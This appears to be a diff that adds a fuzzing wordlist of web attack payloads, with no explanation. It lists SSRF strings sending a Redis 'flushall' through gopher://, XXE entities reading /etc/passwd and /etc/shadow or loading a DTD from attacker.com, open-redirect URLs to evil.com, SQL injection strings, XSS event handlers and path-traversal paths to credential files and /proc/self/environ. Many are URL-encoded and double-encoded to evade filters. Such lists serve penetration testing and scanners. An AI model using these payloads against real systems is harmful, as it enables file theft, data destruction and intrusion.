+gopher%253A//localhost%253A6379/_%252A1%25250d%25250a%25248%25250d%25250aflushall%25250d%25250a
+dict://localhost:6379/info
+dict%3A//localhost%3A6379/info
+dict%253A//localhost%253A6379/info
+<?xml version="1.0"?><!DOCTYPE root [<!ENTITY test SYSTEM "file:///etc/passwd">]><root>&test;</root>
+%3C%3Fxml%20version%3D%221.0%22%3F%3E%3C%21DOCTYPE%20root%20%5B%3C%21ENTITY%20test%20SYSTEM%20%22file%3A///etc/passwd%22%3E%5D%3E%3Croot%3E%26test%3B%3C/root%3E
+%253C%253Fxml%2520version%253D%25221.0%2522%253F%253E%253C%2521DOCTYPE%2520root%2520%255B%253C%2521ENTITY%2520test%2520SYSTEM%2520%2522file%253A///etc/passwd%2522%253E%255D%253E%253Croot%253E%2526test%253B%253C/root%253E
+<?xml version="1.0"?><!DOCTYPE root [<!ENTITY test SYSTEM "file:///etc/shadow">]><root>&test;</root>
+%3C%3Fxml%20version%3D%221.0%22%3F%3E%3C%21DOCTYPE%20root%20%5B%3C%21ENTITY%20test%20SYSTEM%20%22file%3A///etc/shadow%22%3E%5D%3E%3Croot%3E%26test%3B%3C/root%3E
+%253C%253Fxml%2520version%253D%25221.0%2522%253F%253E%253C%2521DOCTYPE%2520root%2520%255B%253C%2521ENTITY%2520test%2520SYSTEM%2520%2522file%253A///etc/shadow%2522%253E%255D%253E%253Croot%253E%2526test%253B%253C/root%253E
+<?xml version="1.0"?><!DOCTYPE root [<!ENTITY test SYSTEM "php://filter/convert.base64-encode/resource=/etc/passwd">]><root>&test;</root>
+%3C%3Fxml%20version%3D%221.0%22%3F%3E%3C%21DOCTYPE%20root%20%5B%3C%21ENTITY%20test%20SYSTEM%20%22php%3A//filter/convert.base64-encode/resource%3D/etc/passwd%22%3E%5D%3E%3Croot%3E%26test%3B%3C/root%3E
+%253C%253Fxml%2520version%253D%25221.0%2522%253F%253E%253C%2521DOCTYPE%2520root%2520%255B%253C%2521ENTITY%2520test%2520SYSTEM%2520%2522php%253A//filter/convert.base64-encode/resource%253D/etc/passwd%2522%253E%255D%253E%253Croot%253E%2526test%253B%253C/root%253E
+<?xml version="1.0"?><!DOCTYPE root [<!ENTITY % remote SYSTEM "http://attacker.com/xxe.dtd">%remote;]><root>&test;</root>
+%3C%3Fxml%20version%3D%221.0%22%3F%3E%3C%21DOCTYPE%20root%20%5B%3C%21ENTITY%20%25%20remote%20SYSTEM%20%22http%3A//attacker.com/xxe.dtd%22%3E%25remote%3B%5D%3E%3Croot%3E%26test%3B%3C/root%3E
+%253C%253Fxml%2520version%253D%25221.0%2522%253F%253E%253C%2521DOCTYPE%2520root%2520%255B%253C%2521ENTITY%2520%2525%2520remote%2520SYSTEM%2520%2522http%253A//attacker.com/xxe.dtd%2522%253E%2525remote%253B%255D%253E%253Croot%253E%2526test%253B%253C/root%253E
+//google.com
+//google.com
+//google.com
+//evil.com
+//evil.com
+//evil.com
+http://evil.com
+http%3A//evil.com
+http%253A//evil.com
+https://evil.com
+https%3A//evil.com
+https%253A//evil.com
+///google.com
+///google.com
+///google.com
+///evil.com
+///evil.com
+///evil.com
+//google.com@evil.com
+//google.com%40evil.com
+//google.com%2540evil.com
+https://google.com@evil.com
+https%3A//google.com%40evil.com
+https%253A//google.com%2540evil.com
+http://evil.com/test
+http%3A//evil.com/test
+http%253A//evil.com/test
+/\evil.com
+/%5Cevil.com
+/%255Cevil.com
+/\/evil.com
+/%5C/evil.com
+/%255C/evil.com
+' OR 1=1
+1' OR 1=1
+' OR '1'='1
+1' OR '1'='1
+' OR "1"="1
+1' OR "1"="1
+' OR 1=1--
+1' OR 1=1--
+' OR 1=1#
+1' OR 1=1#
+' AND 1=1
+1' AND 1=1
+' AND 1=2
+1' AND 1=2
+' UNION SELECT 1
+1' UNION SELECT 1
+' UNION SELECT 1,2
+1' UNION SELECT 1,2
+' UNION SELECT 1,2,3
+1' UNION SELECT 1,2,3
+' ORDER BY 1
+1' ORDER BY 1
+' ORDER BY 2
+1' ORDER BY 2
+' ORDER BY 3
+1' ORDER BY 3
+' HAVING 1=1
+1' HAVING 1=1
+" OR 1=1
+1" OR 1=1
+" OR '1'='1
+1" OR '1'='1
+" OR "1"="1
+1" OR "1"="1
+" OR 1=1--
+1" OR 1=1--
+" OR 1=1#
+1" OR 1=1#
+" AND 1=1
+1" AND 1=1
+" AND 1=2
+1" AND 1=2
+" UNION SELECT 1
+1" UNION SELECT 1
+" UNION SELECT 1,2
+1" UNION SELECT 1,2
+" UNION SELECT 1,2,3
+1" UNION SELECT 1,2,3
+" ORDER BY 1
+1" ORDER BY 1
+" ORDER BY 2
+1" ORDER BY 2
+" ORDER BY 3
+1" ORDER BY 3
+" HAVING 1=1
+1" HAVING 1=1
+` OR 1=1
+1` OR 1=1
+` OR '1'='1
+1` OR '1'='1
+` OR "1"="1
+1` OR "1"="1
+` OR 1=1--
+1` OR 1=1--
+` OR 1=1#
+1` OR 1=1#
+` AND 1=1
+1` AND 1=1
+` AND 1=2
+1` AND 1=2
+` UNION SELECT 1
+1` UNION SELECT 1
+` UNION SELECT 1,2
+1` UNION SELECT 1,2
+` UNION SELECT 1,2,3
+1` UNION SELECT 1,2,3
+` ORDER BY 1
+1` ORDER BY 1
+` ORDER BY 2
+1` ORDER BY 2
+` ORDER BY 3
+1` ORDER BY 3
+` HAVING 1=1
+1` HAVING 1=1
+<script onload=alert(1)>
+<img onload=alert(1)>
+<svg onload=alert(1)>
+<body onload=alert(1)>
+<input onload=alert(1)>
+<textarea onload=alert(1)>
+<select onload=alert(1)>
+<details onload=alert(1)>
+<iframe onload=alert(1)>
+<div onload=alert(1)>
+<a onload=alert(1)>
+<form onload=alert(1)>
+<script onerror=alert(1)>
+<img onerror=alert(1)>
+<svg onerror=alert(1)>
+<body onerror=alert(1)>
+<input onerror=alert(1)>
+<textarea onerror=alert(1)>
+<select onerror=alert(1)>
+<details onerror=alert(1)>
+<iframe onerror=alert(1)>
+<div onerror=alert(1)>
+<a onerror=alert(1)>
+<form onerror=alert(1)>
+<script onfocus=alert(1)>
+<img onfocus=alert(1)>
+<svg onfocus=alert(1)>
+<body onfocus=alert(1)>
+<input onfocus=alert(1)>
+<textarea onfocus=alert(1)>
+<select onfocus=alert(1)>
+<details onfocus=alert(1)>
+<iframe onfocus=alert(1)>
+<div onfocus=alert(1)>
+<a onfocus=alert(1)>
+<form onfocus=alert(1)>
+<script onblur=alert(1)>
+<img onblur=alert(1)>
+<svg onblur=alert(1)>
+<body onblur=alert(1)>
+<input onblur=alert(1)>
+<textarea onblur=alert(1)>
+<select onblur=alert(1)>
+<details onblur=alert(1)>
+<iframe onblur=alert(1)>
+<div onblur=alert(1)>
+<a onblur=alert(1)>
+<form onblur=alert(1)>
+<script onclick=alert(1)>
+<img onclick=alert(1)>
+<svg onclick=alert(1)>
+<body onclick=alert(1)>
+<input onclick=alert(1)>
+<textarea onclick=alert(1)>
+<select onclick=alert(1)>
+<details onclick=alert(1)>
+<iframe onclick=alert(1)>
+<div onclick=alert(1)>
+<a onclick=alert(1)>
+<form onclick=alert(1)>
+<script onmouseover=alert(1)>
+<img onmouseover=alert(1)>
+<svg onmouseover=alert(1)>
+<body onmouseover=alert(1)>
+<input onmouseover=alert(1)>
+<textarea onmouseover=alert(1)>
+<select onmouseover=alert(1)>
+<details onmouseover=alert(1)>
+<iframe onmouseover=alert(1)>
+<div onmouseover=alert(1)>
+<a onmouseover=alert(1)>
+<form onmouseover=alert(1)>
+<script onmouseout=alert(1)>
+<img onmouseout=alert(1)>
+<svg onmouseout=alert(1)>
+<body onmouseout=alert(1)>
+<input onmouseout=alert(1)>
+<textarea onmouseout=alert(1)>
+<select onmouseout=alert(1)>
+<details onmouseout=alert(1)>
+<iframe onmouseout=alert(1)>
+<div onmouseout=alert(1)>
+<a onmouseout=alert(1)>
+<form onmouseout=alert(1)>
+<script onkeydown=alert(1)>
+<img onkeydown=alert(1)>
+<svg onkeydown=alert(1)>
+<body onkeydown=alert(1)>
+<input onkeydown=alert(1)>
+<textarea onkeydown=alert(1)>
+<select onkeydown=alert(1)>
+<details onkeydown=alert(1)>
+<iframe onkeydown=alert(1)>
+<div onkeydown=alert(1)>
+<a onkeydown=alert(1)>
+<form onkeydown=alert(1)>
+../etc/passwd
+../etc/shadow
+../etc/hosts
+../etc/issue
+../var/log/auth.log
+../proc/self/environ
+../../etc/passwd
+../../etc/shadow
+../../etc/hosts
+../../etc/issue
+../../var/log/auth.log
+../../proc/self/environ
+../../../etc/passwd
+../../../etc/shadow
+../../../etc/hosts
+../../../etc/issue
+../../../var/log/auth.log
+../../../proc/self/environ
+../../../../etc/passwd
+../../../../etc/shadow
+../../../../etc/hosts
+../../../../etc/issue
+../../../../var/log/auth.log
+../../../../proc/self/environ
+../../../../../etc/passwd
+../../../../../etc/shadow
+../../../../../etc/hosts
+../../../../../etc/issue
+../../../../../var/log/auth.log
+../../../../../proc/self/environ
+../../../../../../etc/passwd
+../../../../../../etc/shadow
+../../../../../../etc/hosts
+../../../../../../etc/issue
+../../../../../../var/log/auth.log
+../../../../../../proc/self/environ
+../../../../../../../etc/passwd
+../../../../../../../etc/shadow
+../../../../../../../etc/hosts
+../../../../../../../etc/issue
+../../../../../../../var/log/auth.log
+../../../../../../../proc/self/environ
+../../../../../../../../etc/passwd
+../../../../../../../../etc/shadow
+../../../../../../../../etc/hosts
+../../../../../../../../etc/issue
+../../../../../../../../var/log/auth.log
+../../../../../../../../proc/self/environ
+../../../../../../../../../etc/passwd
+../../../../../../../../../etc/shadow
+../../../../../../../../../etc/hosts
+../../../../../../../../../etc/issue
+../../../../../../../../../var/log/auth.log
+../../../../../../../../../proc/self/environ
+../../../../../../../../../../etc/passwd
+../../../../../../../../../../etc/shadow
+../../../../../../../../../../etc/hosts
+../../../../../../../../../../etc/issue
+../../../../../../../../../../var/log/auth.log
+../../../../../../../../../../proc/self/environ
